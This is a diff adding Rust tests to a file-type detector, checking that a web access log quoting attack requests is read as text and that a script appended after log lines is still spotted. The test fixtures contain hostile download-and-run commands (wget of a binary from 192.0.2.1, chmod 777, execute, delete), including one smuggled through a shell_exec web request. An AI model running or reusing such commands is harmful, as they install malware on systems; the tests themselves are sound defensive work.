@@ -1276,3 +1276,24 @@ fn webpack_chunk_registration_is_javascript() {
     let chunk = b"(self.webpackChunk_N_E=self.webpackChunk_N_E||[]).push([[195,465],{61410:(e,s,_)=>{Promise.resolve().then(_.bind(_,10623))}},e=>{e.O(0,[9207],()=>e(e.s=61410)),_N_E=e.O()}]);";
     assert_eq!(detect_from_content(chunk), Some(FileType::JavaScript));
 }
+
+const ATTACK_LOG: &str = concat!(
+    "83.97.20.21 - - [12/Jul/2020:06:25:18 +0200] \"GET / HTTP/1.0\" 301 178 \"-\" \"-\"\n",
+    "211.147.133.66 - - [12/Jul/2020:06:30:44 +0200] \"GET /i.php?s=shell_exec&c='wget ",
+    "http://192.0.2.1/x86 -O t ; chmod 777 t ; ./t ; rm -rf t' HTTP/1.1\" 400 166 \"-\" \"U/2.0\"\n",
+);
+
+#[test]
+fn access_log_quoting_attack_commands_is_text() {
+    assert_eq!(
+        detect_from_content(ATTACK_LOG.as_bytes()),
+        Some(FileType::Text)
+    );
+}
+
+#[test]
+fn log_records_above_a_script_do_not_hide_it() {
+    let script = format!("{ATTACK_LOG}cd /tmp; wget http://192.0.2.1/x86; chmod 777 x86; ./x86\n");
+    assert!(!looks_like_access_log(script.as_bytes()));
+    assert!(looks_like_access_log(ATTACK_LOG.as_bytes()));
+}
